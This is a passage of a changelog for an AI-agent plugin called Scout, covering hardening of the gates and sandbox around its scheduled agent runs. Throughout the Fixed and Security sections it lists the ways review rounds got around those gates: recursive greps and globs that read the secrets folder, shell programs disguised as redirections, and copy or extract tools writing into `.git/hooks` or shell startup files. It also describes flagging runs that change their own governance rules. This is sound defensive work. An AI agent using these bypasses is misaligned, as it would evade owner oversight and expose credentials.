+- **Round 4 of #855's review** (`engine/scout/kb/live_run.py`). A computed command word (`c=set; $c -- "$2"`) or
+  zsh's `$argv` leaves a script's arguments unknown, and an unknown `"$@"`, `${@: -2}` or `$argv` is two words, so
+  `find … -exec bash -c 'cp "${@: -2}"' _ {} +` still has a destination. BSD xargs' `-J` (and `-I`) appends its
+  input when its string isn't in the command, any of it a possible last word. A `cd` to `$PWD`, `$(pwd)` or
+  `$(pwd -P)` lands in the command's own folder (an `-execdir` command's real one); after one the gate can't
+  place there (`"${0%/*}/.."`), or with `CDPATH=` before it, where it lands is unknown. parallel takes its
+  `--header`, `--trim`, `--arg-sep`, `--arg-file-sep` and `--id` values (full names too, not only
+  abbreviations), reads a `--colsep` other than plain text or a plain class as unknown columns, unwraps
+  `--pipe`'s launcher (`env sh`, `'sh -s'`) and treats an interpreter or a shell given a script as running
+  what it can't read, and `--spreadstdin` is `--pipe`. `niceload` is a launcher, `parsort -o` writes its file,
+  and a NUL BSD xargs drops from a name (`.zsh\0rc`) is read both ways.
+- **Round 5 of #855's review** (`engine/scout/kb/live_run.py`). xargs `-J` cuts its input at blanks and puts
+  every argument where its string is; with `-J` or `-I` and a batch (`-n`, `-L`), any argument may be the last
+  there. zsh's flagged `${(@)argv}` and an array a script builds from its arguments (`a=("$@"); "${a[@]}"`)
+  spread them too. In a command run from a find's folder, `$PWD` with an operator (`${PWD%/*}`, `$PWD:h`) is
+  unknown, for a `cd` and for a path written. parallel's `--pipe` keeps a command line's own arguments
+  (`--pipe 'bash -s' A` gives `$1`), runs a non-shell command line it splits (`--pipe 'xargs cp x'`) on what is
+  piped in, takes `--recstart`/`--recend` values, and is read by any prefix (`--pip`, `--pipe-part`).
+- **A copy program's options that run a command are judged as commands** (`engine/scout/kb/other_reads.py`).
+  Each `COPY_PROGRAMS` row now names its command options, and their values are judged as tar's `-I` and
+  `--to-command` were: rsync's `-e`/`--rsh` and `--rsync-path` (and `RSYNC_RSH`), scp's `-S` and `-o
+  ProxyCommand=`/`LocalCommand=`/`KnownHostsCommand=`/`Match exec`, zip's `-TT` and `--unzip-command`, cpio's
+  `--rsh-command`, and tar's `--info-script`/`-F`, `--new-volume-script`, `--rsh-command`, `--rmt-command` and
+  `--set-mtime-command` besides (F12), each also when abbreviated (`--rsync-p=…`). ssh's and sftp's own commands
+  (`-o ProxyCommand=…`, sftp's `-S` and `-D`) are judged before ssh's verdict that it detaches, which `rsync -e
+  'ssh …'` let by, and ssh's `-E` log and an `-o UserKnownHostsFile=` file are writes.
+- **A scheduled run's Grep or Glob that can reach Scout's secrets is denied by what its filter matches, not how it's
+  spelled** (`engine/scout/hooks/kb_read_gate.py`, `engine/scout/kb/hook_paths.py`). The Grep and Glob tools' filter
+  was judged by whether it spelled `scout-secrets`, so `Glob ~/.scout-secr*/**`, `Glob **/token` from `~`, and a
+  Grep from `~` with no filter or with `*.py` passed. The search's path joined with each glob in its filter (braces
+  expanded; a name with no folder taken at any depth, one with a folder anchored at the path) is now matched against
+  every secrets path in the shell's terms, dot folders included; a Grep with no filter, or only exclusions, is
+  denied when its path holds a secrets folder.
+- **A scheduled run's recursive read of a folder that holds Scout's secrets is denied**
+  (`engine/scout/kb/live_run.py`, `engine/scout/kb/raw_read.py`). `grep -r x ~`, `rg x ~`, `cd ~ && rg x`,
+  `find ~ -type f -exec cat {} +`, `find ~ | xargs cat`, `tar -czf out.tgz ~` and their kin read the secrets
+  without naming them. A reader that takes in what the files below a folder hold (`grep -r`, `ugrep`, `rg`, `ag`,
+  `ack`, `diff -r`, `find -exec`, `fd -x`; with no path, the folder it runs in), an archiver's input, an `xargs`
+  reader's listed roots and an unknown program's operands are now a secret read when they hold a secrets folder
+  (`~`, `/`, a parent of `$SCOUT_SECRETS_DIR`), globs judged as patterns. Searches inside the vault or a repository
+  hold none and pass, as does listing names (`ls`, `find` without `-exec`, `tree`, `du`, `rg --files`). An
+  exclusion like `--exclude-dir=.scout-secrets` isn't honoured: a link or another letter case gets past it. The
+  deny now says to search a narrower folder.
+
+### Documentation
+- Publish a long-form analysis of how Scout's agent-written knowledge graph grew, rebuilt day by day from its git history, in Field notes at `docs/writing/knowledge-graph-dynamics.html`, with a graded verdict on the agents' work and the replay and analysis scripts beside it.
+
+## [0.18.27] - 2026-12-03
+
+### Upgrade notes
+- `knowledge-base/research-queue/` stays on disk as history. Nothing writes to it any more, and new vaults no longer get one.
+- If you have customised `RESEARCH.md` (or an upgrade left a `RESEARCH.md.proposed-merge` unresolved), make sure it has the "Lab migration check (before Step 1a)" section from the plugin's `phases/research/research-targets.md`. Without it the one-time grouping never runs and a research run is wanted at every heartbeat. `scoutctl doctor` warns when the grouping has been pending for more than 3 days, or when that section is missing while it is pending; `scoutctl lab migration finish` gives the grouping up.
+- With the vault on more than one Mac, run the update and the first research run on one of them. The other clone sees the committed "Before the lab" section in `lab.md` after it pulls and marks its own migration done. Two clones that update before either has committed will each run the grouping.
+
+### Added
+- **The Changes tab replaces proposals in the run instructions.** Scheduled runs no longer write new entries to `dreaming-proposals.md`. A large, structural or uncertain change to Scout's own instructions or scripts goes in directly, like any other, and is tested and undoable from the app's Changes tab. A change to what Scout may do on its own still waits in `governance-pending/` for the owner's OK in the Changes tab; if the runtime blocks a direct commit, Scout files the same pending item with `governance: false`, and a later run applies it as an ordinary change. Dreaming still applies any proposal already in `dreaming-proposals.md` that was approved or has ripened.
+- **`scoutctl changes snapshot --json`** (`engine/scout/cli.py`, `engine/scout/changes/digest.py`): the three documents the app's Changes tab reads (`changes`, `engagement`, `digest`) from one process. The digest is built from the other two instead of reading both again; `build_digest` takes them as optional input and gives the same digest as before.
+- **An eval seed for governance changes** (`engine/tests/eval/scenarios/governance-dreaming/`, check `governance_pending`): a dreaming run whose feedback asks for more autonomy must file a `governance-pending/` item and commit no governance rule directly. Model-backed, so it runs only by hand with `scripts/eval.sh`.
+- **A guard for the weekly digest DM** (`engine/tests/unit/test_digest_outbound_guard.py`): the DM isn't built yet, and it can't ship without `scoutctl kb check-outbound`, because the digest quotes mistake and wishlist titles.
+- **A `directory` branch for Anthropic's plugin directory.** A new workflow,
+  `.github/workflows/directory-branch.yml`, adds a commit to the `directory` branch on every push to
+  `stable`. Each commit has `stable`'s tree minus the engine's test suite (`plugin/engine/tests/`), which
+  nothing reads at runtime. On the full `stable` branch the directory's checks time out: `plugin/` holds
+  1,153 files there and 405 without the tests. The branch only moves forward, and each commit names the
+  `stable` commit it came from. Marketplace installs still follow `stable`.
+- A scheduled run inside the write sandbox can make engine changes again: `scoutctl engine clone <name>` asks the run broker to make `~/.scout-worktrees/<name>`, which the sandbox kept the run from doing (it refuses the `.git/config` a clone writes). The broker clones Scout's `main` from Scout's own URL (or the engine checkout's origin, when that is exactly Scout's URL and rewrites no URL), with hooks off, no global or system config and no hook templates, checks that the config holds only what `git clone` writes, and moves the clone into place. For a run it uses a clone already there only if it was made in this run, as `engine push` asks. A name is lowercase kebab-case, at most 41 characters; a folder already there is used only if it is a plain clone of Scout's, and a symlink anywhere on the path is refused. The run then edits, runs `git switch -c scout/<name>` and `git commit`, and `scoutctl engine push <name>` (phases/core/git-setup.md).
+- The write sandbox now covers `~/.scout-worktrees`: in a clone's `.git` a run may write only what `git switch -c` and `git commit` write (loose objects, refs, reflogs, `HEAD`, the index, the commit message and the locks they take), never its config, hooks, `info/` or `objects/info/` (alternates). A run can't make, move or remove a clone or any `.git` in one. `engine push` takes the same names as `engine clone` (now at most 41 characters, down from 48).
+- The run broker's engine clones no longer pile up in `~/.scout-worktrees`. A run can't remove a clone, and each may make up to three full clones of Scout, so the owner's side prunes them. Each run's broker does it in the background as it starts, and `scoutctl engine prune` lists them (`--yes` removes them now, `--days N` overrides the age). A clone goes only if the broker's own log (`clone-events.jsonl`) records it as a clone the broker made and its `.git` is still the folder the broker made: it holds the random token the broker wrote in `.git/scout-clone-id` as it made the clone (a run can't write it), and its inode and device, and birth time where the filesystem keeps one, match too (Linux reuses a removed folder's inode at once, so the inode alone proves nothing), and only once it is over a day old and its run is no longer open: when its branch was promoted, when it was discarded, or after `engine_push.prune_after_days` (7 by default) with nothing staged. A clone whose branch waits for review is kept whatever its age. The owner's own clones and worktrees are never touched. A folder made again under the name is left where it is, is no longer counted, and is never listed as one to remove. A clone is renamed to `.scout-pruning.<name>.<random>`, then removed with `rm -rf`, which never follows a link and copes with a tree a run made thousands of folders deep. A clone that can't be removed is kept and said, the others still go, and whatever is left is retried next time.
+- `scoutctl health` shows `engine.clones` (a note): how many clones the broker made, how much disk they took when made, and how many are due to be pruned. The count and size come from the broker's log, never a walk of the folders, and a clone is counted as due only if its folder still passes the same identity check. The broker now records each clone's size, token and `.git` identity in its own log, never in the vault's.
+- `scoutctl kb usage` shows which sessions read which knowledge-base pages, and why, and flags sessions that worked on a project without reading its page. Important pages are 🔴/🟡 project front pages plus any page marked `important: true`; a project's `repo` field (now a string or a list) links it to the repos you work on it in. Run `scoutctl kb usage --backfill` once to load your older sessions. A read counts when a session opens the page's file or names its path to `kb read`, `kb entity` or `kb related`; `kb entity <Name>` and `kb related <Name>` by entity name aren't counted yet, so such a session can show as a miss. Private pages are marked `[private]`, and in `--json` every page carries its label.
+
+### Changed
+- The run broker answers `engine clone` and `engine push` in a worker thread. A run's vault commits and Telegram sends no longer wait behind a clone (up to 600 s) or a push (up to 240 s per git call). A run gets one clone or push at a time: a second one, asked while the first runs, is answered at once with `failed [busy]` and isn't counted against the run's allowance. When the run ends, the broker stops the git of a clone or push still running, with every process it started, instead of making the wrapper wait. Each engine git call now runs in its own process group, so a timeout stops its transport too. A broker stopped mid-clone leaves no staging folder behind for long: the next clone removes it. Partial and shallow clones were ruled out: `engine push`'s clone checks refuse a `shallow` file and promisor config, and its checks read every blob.
+- **Research runs now work the Lab.** A run answers owner comments first, then runs due experiments (attached or detached) and collects finished ones, then advances one or two threads, then proposes new threads; the wrap reports what moved. Ideas left in the inbox become comments on a matching thread or wait for a research run to propose them.
+- **The heartbeat starts research runs from the Lab's state.** It no longer uses the old research queue to decide when a research run fires.
+- **Experiments can run detached for hours.** A supervisor that outlives the run keeps them going, under the owner's switches `lab.detached_max_hours` and `lab.max_detached`. Experiments can also read Hugging Face weights (safetensors only, pinned to a commit) from an owner-side read-only cache (`lab.weights_max_bytes`), use the GPU when `lab.gpu` is on, and declare a disk budget up to `lab.max_total_bytes` with a free-disk floor (`lab.disk_free_floor_bytes`). All of these are off by default.
+- **The run broker's commit refuses any file over 10 MiB under the lab**, and `checkpoints/` folders are never committed.
+- **`lab list --json` and the research run's lab block carry the owner's Lab switches** (`switches`: `experiments`, `detached`, `weights`, `gpu`), so a run plans a detached or model-weights experiment only once the owner has turned that on, and stops retrying a detached one while it is off. The experiments phase also names how a run finds an experiment's run log and checkpoints (`scoutctl kb files --glob …`, `kb read`).
+- **`lab experiment collect` says whether a `not run` is final** (`engine/scout/sandbox/broker.py`): its status line is `experiment not run [final]: <reason>` (the outcome is recorded, or no detached run was started; the run abandons it) or `experiment not run [transient]: <reason>` (anything else, an unknown or older broker's reply included; the next collect retries), so a run no longer matches reason text to decide.
+- **A detached experiment no longer blocks the heartbeat** (`engine/scout/scripts/heartbeat.py`): "is a Scout session running" now looks for a Claude Code process or the runner's retry wrapper by process name (`ps -o ucomm=,args=`), not `pgrep -f 'claude.*scout-'`, which matched the detached supervisor's interpreter path on a plugin-cache install.
+- **Finished detached-run records are pruned** (`engine/scout/lab/runs.py`): a record with its outcome, 30 days old, whose experiment is no longer `running`, goes with its log and stop files at the next detached start. Two detached starts can no longer both slip under `lab.max_detached`: the count and the start happen under one owner-side lock.
+- `scoutctl lab list --json` says, for each thread, whether Scout proposes closing it. The proposal clears once the owner comments to keep the thread going, on the thread or as a reply to the proposal.
+- **Research runs no longer read the research queue.** The first research run after this update groups past research into up to 8 proposed Lab threads for you to approve or reject; open queue items are folded into them or listed in lab.md under "Before the lab".
+- `scoutctl lab migration status|sources|finish` and `lab propose --migration` drive that one-time grouping.
+
+### Fixed
+- **`scoutctl lab list --json` counts close proposals on active and paused threads only** (`engine/scout/lab/summary.py`). `needs_you.close_proposals` used to count Scout's last close comment on a thread the owner had already closed or rejected, so the count never cleared.
+- **A scheduled run that starts before Claude Code has loaded the organization's managed settings is retried, not lost** (`templates/scripts/claude-with-retry.sh.tmpl`, `templates/scripts/run-outcome.sh.tmpl`, `engine/scout/agent_runtimes/exec.py`, `engine/scout/agent_runtimes/claude_code.py`, `engine/scout/health.py`). On an account whose organization publishes managed settings, Claude Code can't start a session until it has loaded them. On 2026-11-26 a morning briefing printed "Claude Code is still loading your organization's settings. <organization> requires them before a session can start; this usually takes a few seconds.", exited 1 with $0.00 spent and no session, 1814 s after it started, and the retry wrapper logged "Failure not classified as transient — no retry". Three changes:
+  - **The retry wrapper retries it.** `TRANSIENT_PATTERNS` now holds that line and the same gate's other "not loaded yet" endings, as Claude Code 2.1.x words them: "couldn't load your organization's settings (timed out)", "…: Anthropic returned an error", "…: Anthropic asked it to retry shortly" and "couldn't reach Anthropic to load your organization's settings". All are matched at the start of a line, with the usual backoff, inside `SCOUT_RETRY_MAX`. The gate's endings a retry can't fix (settings that can't be applied, a network proxy's reply, an account the organization doesn't allow) are still not retried.
+  - **Each attempt's start is watched and recorded; nothing is stopped yet.** For Claude Code, on a vault that already has a transcript folder under `~/.claude/projects`, `scoutctl agent-runtime exec` now stays as the CLI's parent and watches each attempt for `SCOUT_SESSION_START_TIMEOUT_S` (default 300) of awake time. It writes to the run log when the first transcript appeared (`=== Scout session start: … within N s of awake time ===`), or that the attempt would have been stopped for writing none (`=== Scout session start watch: … would have stopped this attempt …`), and whether a session then started late. `run-outcome.sh` copies both into the run's ledger row as `session_start_s` and `session_start_late`. The stop itself (exit 75 and `=== Scout session start timeout: …`, which the wrapper retries when both are present) is off: it needs `SCOUT_SESSION_START_ACTION=stop` in the runner's environment and a retry wrapper that retries exit 75, so an engine newer than the vault's scripts never ends an attempt the wrapper would not retry. Turn the watch off with `SCOUT_SESSION_START_TIMEOUT_S=off`, or in scout-config.yaml with `budget.per_runtime.claude-code.session_start_seconds: off` (`0` and `none` mean off too; a number there may lengthen the wait, never shorten it, and a value the watch can't use is listed with the other ignored `per_runtime` values in `scoutctl agent-runtime show`, the run log and the doctor). The watch stands down when it can't judge: a vault's first run, another runtime, a folder it can't read, or a new transcript under another project folder. A run started ignoring SIGHUP (`nohup`) still ignores it.
+  - **Run health names both.** `run-outcome.sh` files these runs as `failure_class: org_settings`, or `start_timeout` when the stop is on, instead of `unknown`. For `org_settings`, `scoutctl health` says no session started and nothing was spent, and how to check it by hand, instead of pointing at the doctor; like the sign-in race, a streak of only these stays yellow until it has cost three runs. The finding quotes the error without the organization's name.
+- **The KB read gate judges a run's `grep` and `find` as the programs the run's shell starts** (`engine/scout/kb/raw_read.py`, `engine/scout/kb/live_run.py`, `hooks/prefilter.sh`). Claude Code's shell snapshot, which every Bash call of a run sources, runs `grep` as the Claude binary's embedded ugrep and `find` as its embedded bfs. The gate judged them as BSD grep and find, so these got through:
+  - ugrep's own options: `-g`, `-O` and `-t` filters, `!` and `^` exclusions, `-t` prefixes.
+  - Recursion without `-r`: `-3`, `-3-5`, `--depth`, `--index`, `--include-dir`, or a `-g`/`--include` glob holding a `/`.
+  - A folder operand, which ugrep reads one level deep (`grep TODO context` from `action-items/`, `grep -n TODO *`).
+  - `--from` lists.
+  - bfs paths placed after the expression (`find docs -name '*.md' .`).
+
+  A bare `grep`, `egrep`, `fgrep` or `find` is now judged both ways, as itself and as the snapshot's program, and denied if either reads the KB. Called by its path (`/usr/bin/grep`), it is judged as the real program. Every run `grep` now goes to Python, not only `grep -r`.
+- **`-g '!dir'` no longer counts as excluding a folder for ugrep.** ugrep skips files of that name and still searches the folder. Only `!dir/`, `^dir/` and `--exclude-dir` keep a folder out.
+- **A `$(…)` or backtick substitution is judged from the folders the shell may be in by then.** `cd docs; echo $(find .)` is no longer denied as a vault-root listing.
+  - A `cd` narrows those folders only when it surely runs and lands: at the top level, not after `||` or a command that may fail, not in an `if`, a loop, `{ … }` or a function, not backgrounded or in a pipeline, and onto a folder that exists. Otherwise the folder before it stays possible, so `cd nosuchdir; grep -r TODO .` and `false && cd docs; cat $(find .)` are denied.
+  - A substitution a reader takes as its files is a read of what it lists: `cd action-items && cat $(find .)`.
+  - A `cd` inside `( … )` no longer carries past the `)`: `(cd docs); grep -r TODO .` from the vault root.
+- **A search rooted at a substitution's output is placed, or denied.** What `echo`, `printf`, `pwd`, `ls`, `find` or `git ls-files` prints is judged as the paths it is (`grep -r TODO $(echo .)` from the vault root is denied, `$(echo docs)` is not). Any other substitution is a root the gate can't place. A run's grep reads a substitution's folders one level deep: `grep -l TODO $(ls)` from the vault root is denied.
+- **Symlinks count.**
+  - A read that follows the links below its roots, through `find -L`/`-follow`, `grep -R`, `ugrep -S`, `rg -L`, `fd -L`, `ag -f`, `tree -l` or `du -L`, is denied when a link under the root may lead into the KB. If the walk can't finish, it is denied too.
+  - A root, or a `cd` target, is judged with its links resolved: `cd docs/kb5; cat $(find .)` reads the KB when `kb5` links to it.
+  - A `cd` the gate can't place leaves the folder unknown: a flag (`-P`, `-q`, `-`), a stack entry (`+1`, `-0`), a bare `pushd`, `cd OLD NEW`, a `~` form other than `~/…`, a CDPATH the command sets, a `cd` function or alias, `eval`/`source`, autocd however it is spelt (`setopt auto_c_d`, `set -J`), or a folder that doesn't exist yet. Run from an unknown folder, every relative root counts as reaching the KB. A relative path read there is unresolved and recorded.
+  - Folders are tracked the way zsh keeps them, by the name typed (`cd lnk; cd ..` is back where it started). The physical folder counts too wherever a link makes the two differ, since a `chase_links` setting (however it is spelt) makes `cd` follow it. Links are resolved when a read is judged.
+  - A `popd` lands in a folder the shell has been in during the command (where a `pushd`, or an autopushd `cd`, ran), whichever `popd`, subshell or loop pops it; after `dirs` with operands, or any write to `dirstack`, it lands where the gate can't place. A function or alias set through zsh's `functions` or `aliases` table may move the shell too. A command word the gate can't name (`$c`, `$(echo cd)`) may be a `cd`, so the folder after it is unknown. `cd "$(git rev-parse --show-toplevel)"` lands at the vault only when that is the repository git finds walking the physical path; `cd $(pwd)` stays, unless the command redefines git or pwd.
+  - `find -exec cmd {}/…`, ugrep's `-d dereference-recurse`, `tar -h`/`-L` and `zip` without `-y` follow links too.
+- **Here-documents are read as zsh reads them** (quotes, comments and arithmetic included). A body is judged on its own as a program unless it is surely data: read by a program that takes it as data (`cat <<EOF > f`, `git commit -F -`), in a command whose every statement is one of a few external programs that run nothing (`cat`, `tee`, `wc`, `head`, `tail`, `sort` without options, `uniq`, `tr`, `cut`, `mkdir`, spelled literally), and whose text is only plain words (letters, digits and `_/.,:@%+-`, or quotes holding only those and blanks), `|`, `||`, `&&` and `;`, `>`/`>>` (`2>` too) before a plain word, and `<<`/`<<-` before a delimiter: no `$`, backtick, backslash, `=`, brackets, braces, glob or `~`, `#`, `!`, lone `&`, control character, other redirection, keyword or builtin. Anything else could repoint such a name at a program: an assignment (`PATH=scripts:$PATH cat`), a loop variable (`for PATH in x`), an expansion or arithmetic (`${commands[cat]::=/bin/sh}`, `$[PATH=x]`, `$PWD[PATH=x]`), `printf %d PATH=x`, or a builtin that expands an unquoted body in the shell itself (`: <<EOF`). So `bash <<EOF`, `python3 -`, a pipe into `sh`, and a file the command writes and then runs however it runs it (`./x`, `"sh" x`, `$s x`, `awk`, a `path` change) are judged. A data body is not walked as commands, though an unquoted body's substitutions are. A body the gate can't bound for sure is walked whole.
+- **A quoted word that reads like a redirection is a word the shell runs.** `'<'/../../bin/sh` or `"2>"/x/grep` names a program in a folder called `<` or `2>`; the gate no longer drops it as a redirection, so the program and what it reads are judged. A quiet command's quotes may not hold `<`, `>` or `&`.
+- **zsh's other redirection operators are read as operators.** The target of `>|`, `>!`, `>>|`, `>>!`, `>&`, `>>&`, `&>|`, `<>` and `<<<` is the word after it, not the command (`>! cut sh` runs `sh`), and `>|` is no pipe.
+- **A command holding a carriage return, or another blank zsh keeps inside a word (a vertical tab, a no-break space), is denied**, unless the character is only in a here-document's text. zsh reads `cut<CR>/../usr/bin/grep` as one program and `k<CR>` as one file name, where the gate would split. The denial names the character. A two-digit or non-ASCII number before `>` is a word (`10>f` and `٢>f` run `10` and `٢`).
+- **What a lister hands a reader counts.** `echo`/`printf` words with `~` or a brace list are unknown; their globs stand for what they match (`cat $(echo */*.md)`). `git ls-files` covers the files its pathspecs match: all of them with none, none of the KB for `'*.py'`. A run's grep reads each literal or glob operand one level deep from every folder the shell may be in (`cd nosuchdir; grep TODO *`).
+- **`find -L docs` and `find -s docs` are no longer denied as vault-root searches** when no link below them leads into the KB. The gate now reads the paths after find's leading flags.
+- **`scoutctl bootstrap doctor` reports what Claude Code's newest shell snapshot runs for `grep` and `find`** (`engine/scout/kb/shell_shadows.py`). It warns when the snapshot shadows a name, or uses a program or flags, the gate doesn't model.
+
+### Removed
+- **A new vault no longer gets an empty `dreaming-proposals.md`.** The template is gone, now that self-improvements go in directly and are tested and undoable from the Changes tab. An existing vault's file is left exactly as it is, and any proposal in it that is already approved, or an opt-out proposal whose waiting period has passed, is still applied by the next dreaming run, even though the Changes tab doesn't list it.
+
+### Security
+- **A scheduled run's copy or extract program can't write a protected path** (`engine/scout/kb/other_reads.py`,
+  `engine/scout/kb/live_run.py`, `hooks/prefilter.sh`). The run gate judged writes by cp, install, ln and rsync only,
+  so `ditto`, `cpio -p`, `pax -rw`, `tar -x -C`, `unzip -d`, `scp`, `bsdtar -x`, `7z x -o` and Homebrew's GNU names
+  (`gcp`, `gmv`, `ginstall`, `gsed`, …) wrote into the vault's `.git/hooks` or `.git/config`, Claude Code's settings,
+  the shell's startup files or Homebrew's `bin` unjudged (security review of #817, round 8). One table,
+  `COPY_PROGRAMS`, now gives each copy and extract program's sources to the read judges and its destinations to the
+  write judge, which sends them through the same protected-write rules as every other write. An extract (or `ditto`,
+  or a copy of a folder's contents) may write anything below its folder, so a folder that is or holds a protected path
+  is denied, and so is any extract that keeps absolute member paths (`tar -P`, `bsdcpio --insecure`, `unzip -:`, `7z
+  -spf`). A `host:path` operand of scp or rsync is judged as that path under your home, since the host may be this
+  one. A folder inside any repository's `.git`, holding one, or one level above one (the engine-change flow's clones,
+  the engine checkout) is denied too. `split` and `csplit` are judged by their output prefix: one that could complete
+  a protected name in its folder (`~/.zshr` makes `~/.zshrc`), or that is inside any repository's `.git`, is denied,
+  and `split --filter` is judged as a command. `--help` or `--version` doesn't turn the judging off. An abbreviated
+  long option is read as the option it stands for (`tar --dir=` is `--directory`, `cpio --pass` is `--pass-through`),
+  and one that could stand for several is denied. A folder named through `..` is judged where it lands, and a `.git`
+  spelled in any letter case counts, as does writing a `.git` pointer file or anything inside a `.git` folder.
+  bsdtar's `--cd`, zip's `--output-file` and log file, ditto's `--outBom` and `--keepBinariesList`, rsync's
+  `--write-batch` (and a relative `--backup-dir` or `--partial-dir`, below the destination too), the folder rsync's
+  `--files-from` copies into, GNU tar's `--one-top-level`, `--index-file` and `--volno-file` are destinations too, and
+  zip's `-b` and rsync's `-T` folders each take one new file. `cp --parents` and `rsync -R` are judged where the
+  source's whole path lands below the target (and, for rsync, the part after a `/./`), `cp -T` as the target itself,
+  and a backup (`-b`, `--suffix`) of cp, install, rsync, GNU mv and GNU ln as the replaced file's name and its suffix
+  (`--suffix=rc` over `~/.zsh` writes `~/.zshrc`). A GNU backup with no suffix given takes it from
+  `SIMPLE_BACKUP_SUFFIX`, which the gate can't see, so it is judged as writing anywhere.
+- **An option a copy or extract program doesn't have fails closed** (`engine/scout/kb/copy_options.py`): each
+  program's options (long and short, which take a value, which name a written file) are listed from the tools' help
+  and man pages, an abbreviation is matched against all of them, and a call that uses an option outside them, or a
+  letter its implementations read differently (tar `-L`, `-H`, `-s`, `-W`, macOS `cp -S`, bsdcpio `-f`), is judged as
+  writing anywhere. bsdtar's `-W NAME=VALUE` is read as `--NAME=VALUE`, zip's options of more than one letter (`-tt
+  DATE`, `-TT CMD`) as whole words, rsync's own `--no-OPTION` forms as options it has, and `rsync --daemon`, whose
+  paths come from its config, as writing anywhere. Each is read as part of option parsing, so a word that is another
+  option's value (`tar --exclude -W`, `zip -n -tt`) stays that value, and a word after `--` (zip, 7z) is a name. zip's
+  two-letter options are read inside a bundle (`-qtt DATE`), and its `-x`/`-i` take a list of patterns, ended by the
+  next option or a lone `@`, only when the pattern isn't in their own word. A copy or extract judged as writing
+  anywhere is denied as such, not as the first protected path it finds.
+- **A user-writable Homebrew `bin` or `sbin` is protected even under a prefix the user can't write**
+  (`engine/scout/kb/hook_paths.py`): an Intel Homebrew leaves `/usr/local` root's and gives the user `/usr/local/bin`,
+  where the vault's pre-commit hook finds `tr`, `awk` and `git`.
+- **A run that changes its own governance rules without your OK is flagged** (`engine/scout/changes/backstop.py`). Whether a brain edit is a governance change was the run's own call. The engine now reads git and flags every run commit that touches a governance surface unless it applied a `governance-pending/` item you approved: the privacy, autonomy, approval, rollback and commit-rule sections of `SKILL.md`, `DREAMING.md`, `RESEARCH.md` and `RESPOND.md`, any changed line naming those mechanisms, and the `scout-config.yaml` keys `auto_update`, `autonomy`, `budget`, `changes`, `connectors`, `consent`, `delegate`, `features`, `gates`, `governance`, `heartbeat`, `kb_lint`, `lab`, `notify`, `outbound`, `privacy`, `sandbox`, `slack` and `thresholds`. Your own commits and upgrades are never flagged. A rollback is excused only for the brain lines it put back, and only when you asked for it or it undid a run's own change: a run that undoes your commit or an approved item, or changes a setting alongside a rollback, is flagged. Merges are judged too, and a commit the runner recorded is judged whatever date the run gave it. `governance_unstaged` lists a governance file hidden from git (`skip-worktree`, `assume-unchanged`) or edited and left uncommitted. Nothing is refused or undone: `scoutctl changes --json` lists them (`governance_bypassed`, and `governance_bypass` on each change), the digest counts them, and the next dreaming wrap reports each once (`changes due` → `governance_bypassed_unannounced`, then `changes announced --bypassed`). Changes `phases/modes/follow-change-decisions.md` and `feedback-processing.md`, so the next release needs the KB gate.
+- **Nothing a scheduled run makes reaches Scout's public repository without the owner.** A run can't push or open a PR. `scoutctl engine push <name>` asks the run broker to check the run's clone under `~/.scout-worktrees/<name>` and stage its `scout/<name>` branch for the owner, who promotes it with `scoutctl engine promote <name>` (owner-only: refused inside a scheduled run or a sandbox whatever the environment says, and it writes the broker's own review record first, which a run's sandbox can't; it checks the branch again against the vault as it is now and shows how to read the whole diff before `--yes` pushes exactly the checked commit, never forced). `--yes` also needs a terminal and the branch's name typed back. `scoutctl engine list` and `scoutctl engine discard` manage what is staged, and `scoutctl engine inspect <name>` shows a run's clone's commits from a copy the broker makes (never through a symlinked clone, without the run's notes, every hidden character escaped), so nothing the run wrote runs as the owner.
+- The broker checks the clone first. It must be a plain clone of Scout's, made during this run: no symlinked `.git`, gitfile, alternates, hooks, or config a clone doesn't write. The broker then copies the clone's objects and refs without following links into a snapshot of its own, and checks every commit and object there. It refuses a KB path, `.github/`, a top-level file, a path outside main's folders or outside `[A-Za-z0-9._/-]`, a symlink or submodule, a root or merge commit, a file or commit message that isn't UTF-8 text or holds a control or invisible character (a bare carriage return, zero-width, bidi, line separators), anything byte for byte the vault's (its git store or any file in its folder), a private note's name in an added line, commit message or path, a credential-looking string, a long base64 or hex run, and anything over the owner's limits (1,500 added lines, 4,000-character lines, 256 KiB of added text, 2,000-byte messages, sizes, file types). Every line a commit adds is read hunk by hunk, so a line starting `++` or holding a form feed is read whole.
+- The broker remakes each commit under a bot identity and dates of its own, so no identity or date a run chose leaves the machine. It keeps the result in its own folder and pushes it to the owner's private `staging_remote` when one is set, never to Scout's repository (a staging remote that is Scout's, however spelled, is ignored). `scoutctl engine discard` also deletes the branch there. It also files an owner-review record. `scoutctl health` shows branches waiting for review (`engine.review_pending`) and refused stages (`engine.push_refused`, red for vault content, a private name or a credential), from the broker's own log, which a run can't edit.
+- The owner's commands find the run brokers' folder from the account's home, never `$HOME`, and `scoutctl engine promote|discard|list|inspect` are refused in a scheduled run by the KB read gate too. Engine pushes refuse a git older than the 2024 fixes for cloned repositories, and run with lazy fetch, hooks, fsmonitor, replace objects, grafts and global config off. A vault set up to fetch objects lazily is refused.
+- The owner sets these under `"engine_push"` in `~/.local/state/scout/run-brokers/config.json`: `staging_remote`, `identity`, `max_per_run`, `max_commits`, `max_files`, `max_added_lines`, `max_line_chars`, `max_added_bytes`, `max_blob_bytes`, `max_total_bytes`, `max_message_bytes`, `max_copy_bytes`, `suffixes`.
+- **A scheduled run's globbed read of Scout's secrets is denied even when the disk doesn't match it**
+  (`engine/scout/kb/hook_paths.py`, `engine/scout/hooks/kb_read_gate.py`, `engine/scout/kb/live_run.py`). The run
+  gate judged a Bash read of a secret by its literal spelling and by the glob's matches on disk, so
+  `cat ~/.scout-secr*/new-key` passed while the file wasn't there yet, and `cat ~/.scout-secr[^x]ts/key` passed
+  because Python's glob reads `[^x]` as `^` or `x` where the shell reads "not x" (security re-check of #831,
+  round 2). A glob is now also matched as a pattern against every secrets path, in the shell's terms: brackets with
+  `^` or `!` and POSIX classes, letter case ignored, and `**` across folders. The match never backtracks and has a
+  time limit past which it counts as a secret read, since a hook that times out allows the call. Brace lists and
+  zsh groups are expanded before the check (`~/.scout-{secrets,x}/key`), and the disk check reads brackets as the
+  shell does, so a link to the secrets folder is found by `~/lin[^x]/key` too.
+- **A command that may change the shell's glob options is read fail-closed.** Such a command lets a wildcard match
+  a leading `.` and makes extendedglob's `^`, `~`, `#` and `<…>`, ksh's `@(…)`, `!(…)`, `+(…)`, `*(…)` and `?(…)`,
+  and an unexpanded brace list match any name. It counts when:
+  - `setopt`, `unsetopt`, `shopt` or `set` names an option other than the few that leave dot matching and pattern
